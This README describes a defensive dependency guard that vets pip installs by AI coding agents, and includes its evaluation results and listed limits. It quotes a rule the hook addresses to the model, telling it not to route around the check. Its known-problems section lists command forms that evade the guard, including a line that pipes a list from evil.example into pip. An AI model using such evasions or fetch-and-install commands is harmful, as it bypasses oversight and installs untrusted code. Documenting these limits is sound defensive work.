@@ -1,0 +1,164 @@
+# nlip-depsguard
+
+A dependency guard for AI coding agents, reached over NLIP (the Natural Language Interaction Protocol, Ecma standard ECMA-430). Before an agent runs `pip install X`, the guard checks X and everything X pulls in, and answers **allow**, **warn** or **block** with reasons, before anything is installed. It catches package names a model invented, known-malicious packages, and known-vulnerable packages, whether it is the requested package or one of its dependencies. It also warns about a name that exists on PyPI but is one slip from the name of a very popular package. A name that does not exist is blocked, and when it is one slip from a popular name the reason says which (`reqeusts`: "did you mean requests?"). The decision uses no language model, is cached, and fails closed: if the guard cannot find out, it does not say allow.
+
+Entry for the NDSS SafeOSE '27 Open-Source AI Security Hackathon, Focus Area 3, "Security functions at unified control points" ([the hackathon page](https://safe-ose.github.io/hackathons.html#focus-detail-3), read on 12 November 2026). We also propose a new countermeasure for ECMA-434, which has nothing on third-party components today: [docs/ECMA-434-proposal.md](docs/ECMA-434-proposal.md).
+## See it work
+
+```
+$ python scripts/demo_snapshot.py          # starts the NLIP service and asks it nine questions; needs pypi.org; installs nothing
+case                                decision  why
+current requests                    allow     no known advisories in the resolved closure
+old requests with known advisories  block     requests==2.19.0 itself has 5 known advisories: PYSEC-2018-28, ...; 2 transitive dependencies carry known advisories: idna==2.7, urllib3==1.23
+made-up package name                block     not found in registry (possibly hallucinated, removed or mistyped)
+mistyped name of a popular package  block     not found in registry (possibly hallucinated, removed or mistyped); did you mean requests?
+known malicious release             block     known malicious package: MAL-2024-6168 (matched in the malware feed by name, before any registry lookup)
+critical flaw one level down        block     critical advisory in transitive dependency: PYSEC-2018-49 (pyyaml==3.13); closure may be incomplete: ...
+```
+
+(Shortened output of a run on 4 November 2026. The registry part changes as PyPI changes; the advisory data is the pinned snapshot `8fd3fbe55c23`.)
+
+And inside a real agent: Claude Code, with the guard's hook in its settings, is asked to run `pip install requests==2.19.0`. The command does not run, and the model is told why:
+
+```
+nlip-depsguard blocked this command; nothing was installed.
+  BLOCK pypi:requests==2.19.0: requests==2.19.0 itself has 5 known advisories: PYSEC-2018-28, ...; 2 transitive dependencies carry known advisories: idna==2.7, urllib3==1.23
+Do not get around the check (another installer, a URL, a local file or a copy of the package).  Choose another package or version, or tell the user what was found and ask.
+```
+
+(A run of Claude Code 2.1.318 with a stand-in for the model, a fake `pip` that installs nothing and the guard on its pinned advisory snapshot (the default `snapshot` backend), made on or before 10 November 2026. No log of that run is stored, and the end-to-end tests do not print these lines, because they use a small made-up snapshot: [docs/claude-code.md](docs/claude-code.md).)
+
+## Where it sits
+
+One security function at the tool boundary, where an agent calls outside tools and models: a Type-3 security extension, the hackathon page's name for such a check (its Figure 1). It has two parts. The guard decides. The adapter, at the tool boundary, asks the guard before each install and carries out its answer. There are two adapters, and the hook does not use the decorator:
+
+- `guarded_tool` ([nlip_depsguard/agents.py](nlip_depsguard/agents.py)), a Python decorator for an agent whose install tool is a Python function. With its default settings the tool runs on allow, and on warn only when the guard vetted the package. It does not run on block, on a warning about an install the guard did not vet (the decorator has nobody to ask; when the guard's own policy is fail-open, such a warning lets it run), or when the guard cannot be reached or gives no answer it can act on.
+- `claude_code_hook.py` ([docs/claude-code.md](docs/claude-code.md)), a hook that Claude Code runs before every shell command. On block the command does not run. On warn the person is asked. In `bypassPermissions`, `dontAsk` or `plan` mode a question may reach nobody, so there, and in a mode the hook does not know, the command is refused with the reasons; `NLIP_GUARD_HOOK_WARN=deny` refuses it in every mode. On allow, Claude Code's own permission rules decide as before. When the guard cannot be asked, a command that looks like an install does not run, and other commands do.
+
+| Figure 1 | Here |
+|---|---|
+| Agent | a coding agent, unchanged. Run with the guard: Claude Code 2.1.318, with a stand-in for the model (`test_claude_code_e2e.py`). The decorator is tested around a stand-in install tool, also in front of the real guard service (`test_agents.py`), but not inside an agent framework |
+| Type-3 security extension | the adapter (above), and the guard: a separate NLIP service ([nlip_depsguard/guard_server.py](nlip_depsguard/guard_server.py)) on `nlip_sdk` and `nlip_server` 0.1.3, unmodified |
+| NLIP messages | request: an install command or an `install_request` JSON part; reply: text plus a `verdict` part, and a `cyclonedx` part on request |
+| Tool call | the install: `pip install X`, or a shell command that contains one; it runs only when the adapter lets it (above) |
+| LLM calls | none: the decision uses no language model |
+
+The decision uses the message, local state (the cache and the pinned advisory snapshot) and the policy (`guard.Policy`). One input is outside that list: package metadata (which versions exist and what they require) is read from the registry when the decision is made, and recorded and replayed in the tests. Whether that fits the hackathon's rule is a question for the organizers; see [docs/nlip-interface.md](docs/nlip-interface.md).
+
+## Quick start
+
+Nothing here depends on the machine you run it on: the container brings its own Python (3.13), and `constraints.txt` fixes the version of every package.
+
+```
+docker build -t nlip-depsguard .
+docker run --rm --network none nlip-depsguard      # about three minutes, no network: every committed result must come out again, then the tests
+```
+
+It ends with `reproduced: every committed result comes out again` and exit status 0. `make docker` runs both commands. The build needs the network once, to install the packages; the run needs none, and `--network none` shows that nothing is fetched. A few tests need a tool the image does not have (the real `claude` command, `make`, the `openssl` command, a second Python) and are skipped there, each saying so. For the tests that need `claude`, `make docker-claude-code` builds the same image with Claude Code 2.1.318 added (`Dockerfile.claude-code`) and runs them in it, also with no network.
+
+Without Docker, `make reproduce` makes `.venv` with the machine's Python (3.10 or newer) and does the same, and `make reproduce-uv` does it with a Python 3.13 that [uv](https://docs.astral.sh/uv/) fetches itself, so the machine needs no Python at all. The same by hand, on any system with Python 3.10 or newer:
+
+```
+pip install -c constraints.txt -r requirements.txt -r requirements-validate.txt pytest
+python evaluation/reproduce.py --tests        # every committed result must come out again, then the whole test suite
+```
+
+To run the service and to put the guard in front of Claude Code (after that install; `make serve` and `make hook` do the same in `.venv`, and `make serve` also keeps the audit log described below):
+
+```
+uvicorn nlip_depsguard.guard_server:app --port 8765                                 # the NLIP service; it decides from the pinned advisory snapshot
+python3 -I nlip_depsguard/claude_code_hook.py --print-settings                      # the entry that puts the guard in front of Claude Code's shell
+```
+
+The pinned snapshot is the default source of advisories. `NLIP_GUARD_BACKEND` chooses the source by name: `snapshot` (the default, also when unset), `pypi` or `depsdev`. Any other value stops the service at start-up, so that a misspelt name cannot quietly pick another source ([docs/nlip-interface.md](docs/nlip-interface.md), section 2).
+
+To put the guard in front of Claude Code, merge the printed entry into `~/.claude/settings.json` and run `python3 -I nlip_depsguard/claude_code_hook.py --check` ([docs/claude-code.md](docs/claude-code.md)). The tests that run the real `claude` command are skipped when it is not installed.
+
+`reproduce.py` replays 5,648 recorded decisions from recorded registry answers and the pinned advisory snapshot. It exits with status 0 only if each of eight checks gives exactly what is committed (decisions, install-command forms, registry outage, package identifiers and bills of materials, the documentation's example messages, the simulated time saved by fetching dependencies side by side, the look-alike measurements, summary tables). With `--tests` it then runs the test suite. The code needs Python 3.10 or newer. Before the review of our code on 10 November 2026 it was tested on 3.10, 3.12, 3.13 and 3.14 (no logs of those runs are stored); the code as changed since was replayed on 3.13 (12 November 2026). The packages of `requirements-validate.txt`, installed by each of the set-ups above, let it also check the bills of materials against the official CycloneDX JSON schemas and the identifiers against the reference Package-URL parser; without them those two checks are skipped and the output says so.
+
+`make serve` keeps a hash-chained record of every decision in `~/.local/state/nlip-depsguard/audit.jsonl` (under `$XDG_STATE_HOME/nlip-depsguard/` instead when that is set to an absolute path), outside the repository; `make serve NLIP_GUARD_AUDIT=` keeps none. The `uvicorn` command above keeps one only when given `NLIP_GUARD_AUDIT=audit.jsonl`. `python -m nlip_depsguard.auditlog verify ~/.local/state/nlip-depsguard/audit.jsonl` checks that nobody changed the record (details: [docs/nlip-interface.md](docs/nlip-interface.md), section 8).
+
+The service answers callers on the same machine only, unless it is given access tokens (`NLIP_GUARD_TOKENS_FILE`). For other machines, give it tokens and serve it over TLS (`uvicorn ... --ssl-keyfile guard.key --ssl-certfile guard.crt`); the clients take `NLIP_GUARD_TOKEN` and `NLIP_GUARD_CA_FILE`. A message is limited in size, in the number of install requests it may hold and in the time its decision may take, and a caller in how often it may ask: [section 2](docs/nlip-interface.md) says how, and [section 7](docs/nlip-interface.md) lists the limits.
+
+To ask the running service about a package, send an NLIP message to `POST http://127.0.0.1:8765/nlip/`. The exact messages are in [docs/nlip-interface.md](docs/nlip-interface.md); from Python:
+
+```python
+from nlip_depsguard.nlip_clients import NLIPClient
+verdict, bom = NLIPClient("http://127.0.0.1:8765").vet_with_bom("pypi", "requests", "2.19.0")
+print(verdict["decision"], verdict["reasons"])      # block [...]; bom is a CycloneDX document
+```
+
+## What was measured
+
+Everything below is replayed offline by `reproduce.py`, except where a row says otherwise. The test sets are ours (built from pinned public data and a fixed seed), so the numbers show that the mechanism works, not how it performs in the field. Method, baselines and confidence intervals: [evaluation/README.md](evaluation/README.md) and [evaluation/results/summary.md](evaluation/results/summary.md).
+
+| Question | Result |
+|---|---|
+| Invented or mistyped names (200) | all 200 blocked |
+| Known-malicious packages and releases (300: 200 releases, 100 whole packages) | all 300 blocked, also when a simulated registry still lists them as clean (a plain existence check: 0 of 300 then) |
+| Newest release of 300 popular projects | 299 allow, 1 warn, 0 block |
+| Old pins of the same projects | 207 allow, 17 warn, 76 block (checking only the requested package would miss 20 of the 93 alerts) |
+| Dependency closures against `uv` as an independent resolver | 300 of 300 identical (newest releases); 243 of 248 (old pins), the other 5 are flagged "may be incomplete" |
+| 394 install-command forms an agent might write | all 394 read as expected, none passes unnoticed. The table and the code that reads install commands grew together, so this shows that the forms we thought of are read, not how many others are |
+| Registry unreachable (1, 5, 20, 100 % of requests dropped) | fail-closed: no decision became weaker; with fail-closed turned off (`Policy.fail_closed`), 3, 38, 88 and 273 did (of 1,100 decisions) |
+| Registered names one slip from a very popular one: a warning, never a block | 5.8% of the 11,950 names the pinned malware feed lists are one slip from a top-1,000 name, against 0.5% of 5,000 legitimate projects held out of the list (12.1 times as often); of the 916,870 other names PyPI has registered, 1,724 (1 in 532) are flagged, a dated live count that `reproduce.py` does not replay. [evaluation/README.md](evaluation/README.md) |
+| Time per decision, live registry, no cache: a dated live run (4 November 2026, from a datacenter network) that `reproduce.py` does not replay | median 44 ms for a single package, 0.9 s for 16 or more (the guard fetches dependencies side by side; in a simulation with 50 ms per request, the median for 16 or more packages fell from 2.4 s to 1.15 s); replayed from disk 0 to 2 ms |
+| Inside the real Claude Code (2.1.318), not replayed by `reproduce.py`: `python -m pytest tests/test_claude_code_e2e.py`, or `make docker-claude-code` without a local Claude Code | a blocked install never runs; a clean one does; a warning asks the person even under an allow rule, and in `bypassPermissions`, `dontAsk` and `plan` mode it is refused with its reasons; with the guard down installs are held back and other commands run; a hook that crashes, times out or whose interpreter is gone stops the command when the printed settings are used (and, without them, does not: the reason for them); a hook file that is missing stops it either way. For a hook that times out, this holds from Claude Code 2.1.295 on, the first version that knows the setting `onFailure`. About 70 ms added to each shell command. [docs/claude-code.md](docs/claude-code.md) |
+
+## Standards
+
+| Standard | Use here |
+|---|---|
+| ECMA-430 NLIP, ECMA-431 HTTP binding | the guard is an NLIP service: a text message plus labelled JSON parts in, a text summary plus `verdict` (and optionally `cyclonedx`) parts out. [docs/nlip-interface.md](docs/nlip-interface.md) |
+| ECMA-434 security profiles | proposed new entry 7.3.4 Third-Party Component Vetting, with assertions a test can check and our evidence for each. [docs/ECMA-434-proposal.md](docs/ECMA-434-proposal.md). The guard is itself an NLIP agent: how it follows 7.1.1, 7.1.2, 7.2.1, 7.2.4 and 7.2.5 is in section 2 of [docs/nlip-interface.md](docs/nlip-interface.md) |
+| ECMA-427 Package-URL | every package in a verdict is named by its Package-URL, for example `pkg:pypi/requests@2.19.0`, except a conda package and an install whose packages cannot be read (their `purl` is null) |
+| ECMA-424 CycloneDX | on request, a bill of materials (version 1.7, or 1.6) of the vetted closure: dependency edges, advisories, the decision and the data version behind it |
+
+## Where things are
+
+| Path | What |
+|---|---|
+| `nlip_depsguard/guard.py` | the decision engine: dependency resolver, advisory lookup, policy, install-command reader |
+| `nlip_depsguard/guard_server.py` | the NLIP service (`nlip_server` 0.1.3, unmodified) |
+| `nlip_depsguard/access.py` | its front door: access tokens, local callers only without them, limits on message size and on how often a caller may ask |
+| `nlip_depsguard/lookalike.py`, `snapshot_data/popular_pypi.json.gz` | the look-alike rule's question ("is this name one slip from a very popular one?") and its pinned list: the 15,000 most downloaded PyPI projects, names only (0.1 MB); `python -m nlip_depsguard.lookalike reproduce` rebuilds the list from its source (needs network) |
+| `nlip_depsguard/sbom.py` | Package-URLs and the CycloneDX document |
+| `nlip_depsguard/auditlog.py` | the audit log: one hash-chained, optionally signed line per decision, and the command that verifies it |
+| `nlip_depsguard/snapshot.py`, `snapshot_data/` | the pinned advisory snapshot (0.9 MB) and the code that builds, verifies and reads it; `python -m nlip_depsguard.snapshot reproduce` (needs `requirements-build.txt` and network) rebuilds it from the three source repositories at their pinned commits |
+| `nlip_depsguard/agents.py`, `nlip_depsguard/nlip_clients.py` | the adapter `guarded_tool`, and small NLIP HTTP clients. `agents.py` also holds `EgressGuardMixin`, an optional check of an agent's outgoing messages. It cuts out each install command the guard did not let through, and has unit tests but no results in `evaluation/`. It is not part of our hackathon entry, which is one check at one place, the tool boundary |
+| `nlip_depsguard/claude_code_hook.py` | the adapter for Claude Code: a `PreToolUse` hook in one file, standard library only, that fails closed; `--print-settings` and `--check`. [docs/claude-code.md](docs/claude-code.md) |
+| `nlip_depsguard/replay.py`, `fixtures/live/` | recording and replay of registry answers; the answers recorded from the real deps.dev, OSV and PyPI services on 4 November 2026 |
+| `evaluation/` | the evaluation: test sets, recordings, scripts, committed results, `reproduce.py` |
+| `docs/` | the two standards documents, the page on Claude Code and the example NLIP messages, which `docs/make_examples.py` makes from the real code |
+| `scripts/validate_snapshot.py`, `validation/` | checks of the snapshot against PyPI's and OSV's own advisory lists |
+| `scripts/live_check.py`, `scripts/demo_snapshot.py` | live comparison of the three backends (`snapshot`, `pypi`, `depsdev`), and the demo above |
+| `tests/` | the tests; `python -m pytest -q` runs them offline (`pytest.ini` points it there). `tests/test_claude_code_e2e.py` runs the real `claude` command against a stand-in for the model, with the guard on the `snapshot` backend, a small made-up snapshot and a fake registry, and is skipped where `claude` is not installed. `test_nlip_facts.py` checks what the code relies on in `nlip_sdk` and `nlip_server` |
+| `Dockerfile`, `Dockerfile.claude-code`, `Makefile`, `requirements*.txt`, `constraints.txt` | the container (`make docker`), and the same with Claude Code 2.1.318 added, for the hook's end-to-end tests (`make docker-claude-code`); `make reproduce` and `make reproduce-uv` (set up an environment and replay everything), `make test`, `make serve`, `make hook`; the requirements to run, to validate the standards output with the official checkers, and to rebuild the snapshot; the exact version of every package (`make constraints` pins them again) |
+
+## What it does not do
+
+- It finds known problems and one kind of suspicious name. A package that no advisory covers and no malware feed lists is allowed, unless its name is one slip from one of the 1,000 most downloaded projects, which is a warning. In a live run on 4 November 2026, with the guard of that date, 19 of the 42 registered look-alikes in our name pool were allowed (23 without that rule): the rule cannot see a slip of a name shorter than 6 characters (`numpy`, `flask`), or a made-up name that merely sounds right (`requests-client`). The name pool is 849 names made up by fixed rules, 42 of which were registered on PyPI on 4 November 2026 (`evaluation/sets/made_up_pool.json`).
+- It does not read package contents, check hashes, or run anything. It does not read lock files or manifests either: an install from them (`uv sync`, `npm ci`, `pip install -r requirements.txt`) is answered warn, because the guard cannot see what they list.
+- Dependency data comes from the registry when the decision is made (recorded and replayed in the tests); the advisory data is frozen at the snapshot date.
+- Measured end to end for PyPI only. The guard as served (the default `snapshot` backend) vets PyPI packages only, and answers warn for an npm, cargo, Go or conda package ("ecosystem ... is not supported"). The `depsdev` backend also vets npm, through deps.dev and OSV, and has five recorded live cases and one recorded malicious npm release. No backend vets cargo, Go or conda packages, although their install commands are read.
+- Old releases that publish no machine-readable dependency list leave the closure incomplete, and so does a version conflict that the resolver cannot settle, because it does not backtrack; the guard says so and answers at least warn.
+- It works out every dependency tree for one fixed environment, Python 3.12 on Linux x86_64 (`PY_ENV` in `nlip_depsguard/guard.py`), so that the answer does not depend on the machine the guard runs on. A dependency that only another platform or Python version pulls in is not followed, so it is not vetted. For an install with no version, the `snapshot` and `pypi` backends vet the newest release that installs on Python 3.12; on another Python an installer may pick another one (`guarded_tool` pins the install to the release vetted; the hook does not change the command).
+- The guard reads one command at a time, and only its text. A script the agent writes and then runs (`bash setup.sh`) is not looked into. An index set by an earlier command (an exported `PIP_INDEX_URL`) or written into a configuration file by other means is not seen. A command the guard does not take for an install (`gem install`, `apt-get install`, `brew install`), or one whose installer or verb is only a shell variable (`p=pip; $p install x`, `pip $VERB x`), is not vetted: the guard answers that it found no install in it, so in Claude Code it runs. Text that only mentions an install is read as one, a false alarm: in `grep -rn "pip install" README.md` the guard finds an install of a package named `README.md`. How often such false alarms happen in real sessions was not measured.
+- Claude Code: tried with 2.1.318 on Linux, and on 11 and 12 November 2026 with 2.1.234 on macOS, where 26 of the 29 end-to-end tests passed and the 3 that need the setting `onFailure` (Claude Code 2.1.295 or later) were skipped. No log of these runs is stored, and they were made on an earlier version of the hook, before its last changes; they have not been repeated on the code described here. On a version before 2.1.295, a hook that Claude Code stops waiting for lets the command run. The question to the person in a terminal session was not tried by hand.
+- Access control is simple: static bearer tokens read from a file, TLS served by uvicorn, a per-caller rate limit that lives in one process. No expiry or scopes for tokens, no OAuth.
+- The audit log shows that a record was changed; it does not stop anyone from changing it (the last lines can be cut off unnoticed unless you noted the head elsewhere, and whoever holds the key can rewrite everything).
+- **Known problems in the command reader, found on 12 November 2026 and not fixed.** Each was checked again on the current code:
+  - An install inside a quoted string, with a quoted argument of its own, loses the packages after that argument. In `bash -c 'pip install "clean" badlib==1.0'` only `clean` is vetted, so the command is allowed.
+  - An install inside `$(...)` or backticks, among the arguments of another install, is not vetted. `pip install clean==1.0 $(pip install badlib==1.0)` gets a warn (the person is asked) instead of a block.
+  - When two installs in one command have the same text, the guard keeps only the first. In `cat reqs.txt | xargs pip install; curl -s https://evil.example/l.txt | xargs pip install`, the second, a list fetched from a remote address, is dropped. On its own it gets a block; here the answer is a warn.
+  - The hook's own check, which decides when the guard cannot be asked, misses some forms that the guard reads, such as `$(which npm) x evilpkg`. A command longer than the guard's message limit (256 KiB) is judged by that check alone, so such a command can run without a check.
+  - The word `yarn` anywhere is read as an install from the project's lock file, so `which yarn` or `brew install yarn` gets a warn: a false alarm.
+  - `PIP_PRE` or `UV_PRERELEASE`, set for one command, is applied to every install by that installer in the text, so the guard can vet a pre-release that pip does not install.
+
+The full list, with what each limit means for the standard's entry, is in section 7 of [docs/ECMA-434-proposal.md](docs/ECMA-434-proposal.md).
+
+## Data and credits
+
+The advisory snapshot is a trimmed copy of the PyPA Advisory Database and the GitHub Advisory Database (both [CC BY 4.0](https://creativecommons.org/licenses/by/4.0/)) and OpenSSF Malicious Packages ([Apache 2.0](LICENSES/Apache-2.0.txt)), at pinned commits; the list of popular names is the ranking of [hugovk/top-pypi-packages](https://github.com/hugovk/top-pypi-packages) at a pinned commit, names and order only; credit and details are in [snapshot_data/ATTRIBUTION.md](snapshot_data/ATTRIBUTION.md). Package metadata comes from PyPI; `fixtures/live/` also holds answers of deps.dev and OSV. The recordings in `evaluation/recordings/` and `fixtures/live/` are cut down to the fields the guard reads, plus a few small fields of PyPI's answers that it does not read, such as the upload time of each file (`replay.py` lists the PyPI fields it keeps).
+
+Licence: MIT, see [LICENSE](LICENSE). It covers the code and our own text. The data files (the advisory snapshot, the list of popular names, the recorded registry answers) keep the licences of their sources, named above.
